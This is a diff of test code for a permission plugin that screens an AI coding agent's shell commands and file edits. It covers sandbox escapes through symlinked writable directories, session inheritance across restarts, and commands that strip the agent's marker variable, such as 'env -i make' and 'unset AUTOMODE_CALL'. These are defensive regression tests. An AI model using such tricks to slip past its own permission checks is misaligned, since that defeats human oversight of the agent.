@@ -2745,5 +3678,152 @@ describe("council project review 1, round 10: the shell's locale", () => {
     assert.equal(odd.permission.effect, "ask");
     assert.match(odd.permission.message, /LC_ALL/);
     assert.equal((await call(host, "ls", { sessionID: "cp1r10", env: { LC_ALL: "C.UTF-8" } })).permission.effect, "allow");
+  });
+});
+
+// Council project review 10, round 23 (Opus, by probe: a `git` copied through the link ran in the
+// plugin's process): an allowedPaths or sandboxWritable directory configured through a link is a
+// place a call can write where it leads too, so the plugin's own PATH leaves that out.
+test("review 10: a writable directory configured through a link is left out of the plugin's PATH where it leads", async () => {
+  const home = fs.realpathSync(fs.mkdtempSync(path.join(os.homedir(), "r23-link-")));
+  try {
+    for (const key of ["allowedPaths", "sandboxWritable"]) {
+      const real = path.join(home, `${key}-real`);
+      const link = path.join(home, `${key}-link`);
+      fs.mkdirSync(path.join(real, "bin"), { recursive: true });
+      fs.symlinkSync(real, link);
+      await start({ [key]: [link] });
+      assert.equal(pluginPath(`${real}/bin:/usr/bin`), "/usr/bin", key);
+      assert.equal(pluginPath(`${link}/bin:/usr/bin`), "/usr/bin", key);
+    }
+  } finally {
+    fs.rmSync(home, { recursive: true, force: true });
+  }
+});
+
+test("review 10: after a restart, a subagent's session counts as its resumed parent does, whichever speaks first", async () => {
+  fs.writeFileSync(path.join(project, "Makefile"), "all:\n\t@true\n");
+  try {
+    // The first process sees session p.
+    const first = await start({ useClassifier: false });
+    await call(first, "ls", { sessionID: "r24-p" });
+    await first.stop();
+    hosts.splice(hosts.indexOf(first), 1);
+    // After the restart, p starts a subagent, whose first call comes before any of p's.
+    sessionParents.set("r24-c", "r24-p");
+    sessionParents.set("r24-gc", "r24-c");
+    const second = await start({ useClassifier: false });
+    { const n = await call(second, "make", { sessionID: "r24-new" }); assert.equal(n.permission.effect, "allow", `the fixture: a build in a new session that wrote nothing: ${n.permission.message}`); }
+    // (Round 25, Opus: a fork of it carries its conversation too; it speaks first here, as every
+    // session shares one record and a mark the next one makes would hide its own.)
+    sessionForks.set("r25-f", "r24-p");
+    const fork = await call(second, "make", { sessionID: "r25-f" });
+    assert.notEqual(fork.permission.effect, "allow", fork.permission.message);
+    const child = await call(second, "make", { sessionID: "r24-gc" });
+    assert.notEqual(child.permission.effect, "allow", child.permission.message);
+  } finally {
+    sessionParents.clear();
+    sessionForks.clear();
+    fs.rmSync(path.join(project, "Makefile"), { force: true });
+  }
+});
+
+test("review 10: a second instance in the process leaves the first one's writable places out of the plugin's PATH", async () => {
+  // Two locations outside the temp directories (which always count), each with an instance.
+  const hook = () => ({ hook: async () => ({ dispose: async () => {} }) });
+  const setup = (directory: string) => (plugin as any).setup({ options: undefined, location: { directory }, tool: hook(), shell: hook(), permission: hook(), event: { subscribe: ({ signal }: { signal: AbortSignal }) => (async function* () { await new Promise<void>((r) => signal.addEventListener("abort", () => r())); })() } });
+  const [a, b] = ["r25-a", "r25-b"].map((n) => {
+    const d = path.join(home, n);
+    fs.mkdirSync(path.join(d, "bin"), { recursive: true });
+    return d;
+  });
+  const kept = (d: string) => pluginPath(`${d}/bin:/usr/bin`).split(":").includes(`${d}/bin`);
+  try {
+    assert.ok(kept(a) && kept(b), "the fixture: neither is a place a call can write before any instance");
+    const disposeA = await setup(a);
+    assert.ok(!kept(a), "the first instance's project is left out");
+    const disposeB = await setup(b);
+    try {
+      assert.ok(!kept(a), "the first instance's project, with the second set up");
+      assert.ok(!kept(b), "the second instance's project");
+    } finally {
+      await disposeB();
+    }
+    assert.ok(!kept(a), "the first instance's project, the second disposed of");
+    assert.ok(kept(b), "the second's project no longer counts once it is gone");
+    await disposeA();
+  } finally {
+    for (const d of [a, b]) fs.rmSync(d, { recursive: true, force: true });
+  }
+});
+
+describe("council project review 10, round 26: an edit waits for no call that may still write on its path", () => {
+  test("an edit asks while an allowed call that writes in the project may still be running", async () => {
+    const host = await start({ useClassifier: false });
+    const linker = decidedCall(host, "sleep 1; ln -s ../r26-elsewhere r26-d", "cp10r26");
+    await linker.decision;
+    for (const resource of [path.join(project, "r26-d"), "r26-d", path.join(project, "r26-d", "pre-commit")]) {
+      const permission: any = { sessionID: "cp10r26", action: "edit", resources: [resource], effect: "allow" };
+      await host.permission(permission);
+      assert.equal(permission.effect, "ask", resource);
+      assert.match(permission.message, /may still be running/);
+    }
+  });
+  test("an edit named through a link to the project waits too", async () => {
+    const host = await start({ useClassifier: false });
+    const link = path.join(home, "r27-plink");
+    fs.symlinkSync(project, link);
+    try {
+      const linker = decidedCall(host, "sleep 1; ln -s ../r26-elsewhere r27-d", "cp10r27-l");
+      await linker.decision;
+      const permission: any = { sessionID: "cp10r27-l", action: "edit", resources: [path.join(link, "r27-d")], effect: "allow" };
+      await host.permission(permission);
+      assert.equal(permission.effect, "ask");
+      assert.match(permission.message, /may still be running/);
+    } finally {
+      fs.rmSync(link, { force: true });
+    }
+  });
+  test("a call that only reads holds no edit back", async () => {
+    const host = await start({ useClassifier: false });
+    const reader = decidedCall(host, "sleep 1; ls", "cp10r26-ls");
+    await reader.decision;
+    const permission: any = { sessionID: "cp10r26-ls", action: "edit", resources: [path.join(project, "r26-e.txt")], effect: "allow" };
+    await host.permission(permission);
+    assert.equal(permission.effect, "allow", permission.message);
+  });
+});
+
+describe("council project review 10, round 27: with the sandbox off, a call that may drop its marker asks", () => {
+  test("env's long options by a prefix ask too, where the model would allow the call", async () => {
+    // (Round 38, Opus: `env --ignore-e make` goes to the model, and an allow of its would run a
+    // call that drops the marker.)
+    const server = http.createServer((_req, res) => {
+      res.setHeader("content-type", "application/json");
+      res.end(JSON.stringify({ answers: { risky: { noul: 0.01 } } }));
+    });
+    await new Promise<void>((r) => server.listen(0, "127.0.0.1", () => r()));
+    try {
+      const port = (server.address() as { port: number }).port;
+      const host = await start({ sandbox: false, classifier: { endpoint: `http://127.0.0.1:${port}` } });
+      for (const command of ["env --ignore-e make", "env --ignore-env make", "env --ignore-environ make"]) {
+        const { permission } = await call(host, command, { sessionID: "cp10r38" });
+        assert.equal(permission.effect, "ask", `${command}: ${permission.message}`);
+        assert.match(permission.message ?? "", /empty its environment/, command);
+      }
+    } finally {
+      await new Promise((r) => server.close(r));
+    }
+  });
+  test("exec -c, env -i and the variable's name ask; the same work without them is allowed", async () => {
+    const host = await start({ useClassifier: false, sandbox: false });
+    for (const command of ["exec -c bash -c 'sleep 30; make'", "exec -cl make", "env -i make", "env - make", "env -u AUTOMODE_CALL make", "unset AUTOMODE_CALL; make", "AUTOMODE_CALL= make"]) {
+      const { permission } = await call(host, command, { sessionID: "cp10r27" });
+      assert.equal(permission.effect, "ask", command);
+    }
+    for (const command of ["bash -c 'sleep 30; make'", "make", "sleep 1; make"]) {
+      const { permission } = await call(host, command, { sessionID: "cp10r27" });
+      assert.equal(permission.effect, "allow", `${command}: ${permission.message}`);
+    }
   });
 });
